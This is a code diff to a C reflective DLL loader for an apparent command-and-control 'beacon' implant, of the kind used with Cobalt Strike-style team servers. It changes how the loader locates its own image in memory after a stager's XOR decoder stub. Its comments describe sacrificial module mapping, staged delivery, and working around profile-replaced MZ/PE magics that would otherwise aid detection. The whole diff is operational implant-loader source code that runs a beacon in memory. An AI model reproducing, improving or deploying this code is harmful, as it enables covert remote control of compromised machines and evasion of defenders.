@@ -14,7 +14,11 @@
  *     udrl/check_object.py asserts every point of this on the built object.
  *   - at runtime the artifact container holds the patched DLL as a FLAT FILE
  *     copy in memory and calls this export (the DOS header stub jumps to it;
- *     nothing is passed in). The loader maps the beacon image into a
+ *     nothing is passed in). The loader finds its own image by walking down
+ *     from its own address for the header whose export table points back at
+ *     it (bw_is_home) - the copy may sit anywhere inside the container's
+ *     buffer (a stager's starts 0x18 bytes in, behind the XOR decoder) -,
+ *     maps the beacon image into a
  *     sacrificial module, calls DllMain(base, DLL_METASPLOIT_ATTACH(4),
  *     lpParameter) and NEVER returns (our DllMain starts the beacon loop on
  *     reason 4, not PROCESS_ATTACH).
@@ -56,6 +60,8 @@ typedef unsigned long long BW_PTR;                  /* pointer-sized unsigned */
 #define BW_LDR_BASENAME     0x60                    /* entry->BaseDllName.Buffer */
 #define BW_REL_BASED        10                      /* IMAGE_REL_BASED_DIR64 */
 #define BW_ORD_FLAG         0x8000000000000000ULL
+#define BW_MACHINE          IMAGE_FILE_MACHINE_AMD64
+#define BW_OPT_MAGIC        IMAGE_NT_OPTIONAL_HDR64_MAGIC
 #elif defined(_M_IX86)
 typedef unsigned long BW_PTR;
 #define BW_HOSTS            5
@@ -67,6 +73,8 @@ typedef unsigned long BW_PTR;
 #define BW_REL_BASED        3                       /* IMAGE_REL_BASED_HIGHLOW */
 #define BW_ORD_FLAG         0x80000000UL
 #define BW_REENTRY          0xB7E2D0A5UL
+#define BW_MACHINE          IMAGE_FILE_MACHINE_I386
+#define BW_OPT_MAGIC        IMAGE_NT_OPTIONAL_HDR32_MAGIC
 #else
 #error "udrl/ReflectiveLoader.c builds for x64 or x86 only"
 #endif
@@ -114,6 +122,108 @@ static __forceinline int bw_wieq(const unsigned short * a, const unsigned short 
         a++; b++;
     }
     return *a == *b;
+}
+
+#if defined(_MSC_VER) && !defined(__clang__)
+/* MSVC's auto-vectorizer versions a loop with a runtime check of the CRT's
+ * __isa_available when the vector form wants more than SSE2. That is an
+ * external symbol: the bake carries this section only, so the team server
+ * rejects the object (the 2026-11-22 MSVC build had exactly this reloc in
+ * the drip-marker scan and only the clang build of that day stayed usable).
+ * No loop in this file needs a vector form - they all run once, at boot. */
+#define BW_NO_VECTOR __pragma(loop(no_vector))
+#else
+#define BW_NO_VECTOR
+#endif
+
+/* is the page that holds p committed and readable? (the scan below never
+ * touches memory this did not vouch for) */
+static __forceinline int bw_readable(BW_VQUERY pVQ, const void * p) {
+    MEMORY_BASIC_INFORMATION mbi;
+    if (pVQ(p, &mbi, sizeof(mbi)) == 0)
+        return 0;
+    return mbi.State == MEM_COMMIT && (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) == 0;
+}
+
+/* Where an RVA sits in a flat file copy of the image. The sleeve templates
+ * are built with FileAlignment 0x200 and SectionAlignment 0x1000, so a raw
+ * offset is NOT the RVA (.text: RVA 0x1000, raw 0x400; the x64 export:
+ * RVA 0x23d90, raw 0x23190). 0xFFFFFFFF when no section holds it. */
+static __forceinline DWORD bw_to_flat(IMAGE_NT_HEADERS * nth, DWORD rva) {
+    IMAGE_SECTION_HEADER * sec = IMAGE_FIRST_SECTION(nth);
+    WORD i, n;
+    if (rva < nth->OptionalHeader.SizeOfHeaders)
+        return rva;
+    n = nth->FileHeader.NumberOfSections;
+    for (i = 0; i < n; i++) {
+        DWORD va = sec[i].VirtualAddress;
+        DWORD sz = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
+        if (rva >= va && rva - va < sz)
+            return rva - va + sec[i].PointerToRawData;
+    }
+    return 0xFFFFFFFF;
+}
+
+/* Is c the DOS header of the image we are running from?
+ *
+ * It does NOT look for MZ / PE\0\0: the profile may replace both (the stock
+ * Fortra loader carried those two magics as compares and the team server
+ * patched them per export - BeaconRDLL.fixLoaderMZ / fixLoaderPE); the
+ * fields around them are what a profile cannot change. A candidate passes
+ * when it parses as an image of our architecture whose export table puts a
+ * function exactly where we sit in the file copy (the loader IS the export,
+ * so that ties the header to US: an image embedded in the beacon's own data
+ * cannot pass by accident). x86's pc is a return address a few bytes into
+ * the function, hence the 0x200 slack instead of an exact match.
+ * Every read past the candidate's first 0x40 bytes is vouched for with
+ * VirtualQuery before it is made. */
+static __forceinline int bw_is_home(BW_VQUERY pVQ, unsigned char * c, BW_PTR pc) {
+    DWORD lf, mine, nfuncs, i, soi, exp_rva, nsec, of;
+    IMAGE_NT_HEADERS * nth;
+    IMAGE_EXPORT_DIRECTORY * ed;
+    DWORD * funcs;
+
+    lf = *(DWORD *)(c + 0x3C);
+    if (lf < 0x40 || lf >= 0x10000)
+        return 0;
+    nth = (IMAGE_NT_HEADERS *)(c + lf);
+    if (!bw_readable(pVQ, nth) || !bw_readable(pVQ, (unsigned char *)nth + 0x100))
+        return 0;
+    if (nth->FileHeader.Machine != BW_MACHINE
+        || nth->FileHeader.SizeOfOptionalHeader != sizeof(IMAGE_OPTIONAL_HEADER)
+        || nth->OptionalHeader.Magic != BW_OPT_MAGIC)
+        return 0;
+    nsec = nth->FileHeader.NumberOfSections;
+    soi  = nth->OptionalHeader.SizeOfImage;
+    if (nsec == 0 || nsec > 96 || soi == 0 || soi > 0x10000000UL)
+        return 0;
+    if (!bw_readable(pVQ, (unsigned char *)IMAGE_FIRST_SECTION(nth) + sizeof(IMAGE_SECTION_HEADER) * nsec))
+        return 0;
+    exp_rva = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    if (exp_rva == 0 || exp_rva + sizeof(IMAGE_EXPORT_DIRECTORY) > soi)
+        return 0;
+    of = bw_to_flat(nth, exp_rva);
+    if (of == 0xFFFFFFFF)
+        return 0;
+    ed = (IMAGE_EXPORT_DIRECTORY *)(c + of);
+    if (!bw_readable(pVQ, ed) || !bw_readable(pVQ, (unsigned char *)ed + 0x28))
+        return 0;
+    nfuncs = ed->NumberOfFunctions;
+    if (nfuncs == 0 || nfuncs > 4096)
+        return 0;
+    of = bw_to_flat(nth, ed->AddressOfFunctions);
+    if (of == 0xFFFFFFFF)
+        return 0;
+    funcs = (DWORD *)(c + of);
+    if (!bw_readable(pVQ, funcs) || !bw_readable(pVQ, funcs + (nfuncs - 1)))
+        return 0;
+    mine = (DWORD)(pc - (BW_PTR)c);
+    for (i = 0; i < nfuncs; i++) {
+        of = bw_to_flat(nth, funcs[i]);
+        if (of != 0xFFFFFFFF && of <= mine && mine - of < 0x200)
+            return 1;
+    }
+    return 0;
 }
 
 static __forceinline unsigned long bw_hash(const char * s) {
@@ -273,7 +383,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     BW_SLEEP       pSleep;
     IMAGE_NT_HEADERS * nth;
     IMAGE_SECTION_HEADER * sec;
-    DWORD nsec, i, j;
+    DWORD nsec, i;
     DWORD size_of_image;
     unsigned char * sc_base = NULL;
     SIZE_T sc_span = 0;
@@ -318,18 +428,29 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     if (pVQ == NULL)
         return 0;
 
-    /* this function runs FROM the wall (.text). Locate the image that owns
-     * us: every real execution context (injectors, sRDI-style hosts, our
-     * append-template) copies the flat image into its own VirtualAlloc and
-     * calls into it, so the region's AllocationBase IS the image base -
-     * magic-agnostic and one syscall. Use it first.
+    /* this function runs FROM the wall (.text) of a flat copy of the image.
+     * Locate the image that owns us: walk DOWN from our own address, byte by
+     * byte, and take the first header that claims us as an export
+     * (bw_is_home). Never lower than the allocation we sit in, and never
+     * more than 4MB.
      *
-     * magic_mz_x64/magic_pe caveat, why the header scan is only a FALLBACK:
-     * a magic-patched image has no MZ/PE anywhere, so the old scan-first
-     * order walked 4096 pages DOWN - 16MB below a fresh VirtualAlloc is
-     * routinely unmapped, and the probe read faults before the fallback
-     * ever ran. The scan still covers exotic in-place contexts, but only
-     * after VirtualQuery has failed. */
+     * Why not the allocation's base: that was the whole story until the
+     * first staged test (2026-12-06, run under cdb). A stager downloads the
+     * stage into one VirtualAlloc buffer whose first bytes are the team
+     * server's XOR decoder stub and key (ArtifactUtils.XorEncode: on x64
+     * xor64.bin + a 4-byte key, 0x18 bytes - the DLL began at +0x18; the x86
+     * prefix is another stub with 1..31 random bytes in it), and every
+     * launcher is free to put the image wherever it likes inside its own
+     * buffer. The allocation base handed back garbage: e_lfanew 0x8364ffff,
+     * fault at once. The old fallback - MZ + PE\0\0 on 4K steps - could not
+     * have helped either: a header 0x18 into a page is not on any step, the
+     * probe read pages it had not vouched for, and a profile may replace
+     * both magics.
+     *
+     * Only pages VirtualQuery calls committed and readable are scanned. A
+     * candidate in the last 0x40 bytes of a page keeps its e_lfanew on the
+     * next page, so those are only considered when that page is readable
+     * too. */
     {
         MEMORY_BASIC_INFORMATION mbi;
 #if defined(_M_X64)
@@ -337,19 +458,33 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
 #else
         BW_PTR pc = (BW_PTR)_ReturnAddress();
 #endif
+        unsigned char * mine = (unsigned char *)(pc & ~(BW_PTR)0xFFF);
+        unsigned char * floor = mine - 0x400000;
+        unsigned char * page;
+
         flat = NULL;
-        if (pVQ((LPCVOID)(pc & ~0xFFFULL), &mbi, sizeof(mbi)) != 0
-            && mbi.AllocationBase != NULL)
-            flat = (unsigned char *)mbi.AllocationBase;
-        if (flat == NULL) {
-            for (j = 0; j < 4096; j++) {
-                unsigned char * page = (unsigned char *)(pc & ~0xFFFULL) - (BW_PTR)j * 0x1000;
-                if (*(WORD *)page == IMAGE_DOS_SIGNATURE) {
-                    DWORD lf = *(DWORD *)(page + 0x3C);
-                    if (lf < 0x1000 && *(DWORD *)(page + lf) == IMAGE_NT_SIGNATURE) {
-                        flat = page;
-                        break;
-                    }
+        if (pVQ((LPCVOID)mine, &mbi, sizeof(mbi)) != 0
+            && mbi.AllocationBase != NULL
+            && (unsigned char *)mbi.AllocationBase > floor)
+            floor = (unsigned char *)mbi.AllocationBase;
+        for (page = mine; page >= floor && flat == NULL; page -= 0x1000) {
+            unsigned char * lo = page < floor ? floor : page;
+            unsigned char * top = page + 0x1000;
+            unsigned char * c;
+            if (top > (unsigned char *)pc)
+                top = (unsigned char *)pc;
+            if (!bw_readable(pVQ, page))
+                continue;
+            if (top > page + 0xFC0 && !bw_readable(pVQ, page + 0x1000))
+                top = page + 0xFC0;
+            BW_NO_VECTOR
+            for (c = top; c > lo; ) {
+                DWORD lf;
+                c--;
+                lf = *(DWORD *)(c + 0x3C);
+                if (lf >= 0x40 && lf < 0x10000 && bw_is_home(pVQ, c, pc)) {
+                    flat = c;
+                    break;
                 }
             }
         }
@@ -506,18 +641,6 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * Zeroed marker / pre-C-56 stage = plain whole-section copies. */
     {
         DWORD file_len = 0, drip_ms = 0;
-#if defined(_MSC_VER) && !defined(__clang__)
-        /* MSVC's auto-vectorizer versions a loop with a runtime check of the
-         * CRT's __isa_available when the vector form wants more than SSE2.
-         * That is an external symbol: the bake carries this section only, so
-         * the team server rejects the object (the 2026-11-22 MSVC build had
-         * exactly this reloc in the drip-marker scan and only the clang
-         * build of that day stayed usable). No loop in this function needs
-         * a vector form - they all run once, at boot. */
-#define BW_NO_VECTOR __pragma(loop(no_vector))
-#else
-#define BW_NO_VECTOR
-#endif
         BW_NO_VECTOR
         for (i = 0; i < nsec; i++) {
             DWORD endr = sec[i].PointerToRawData + sec[i].SizeOfRawData;
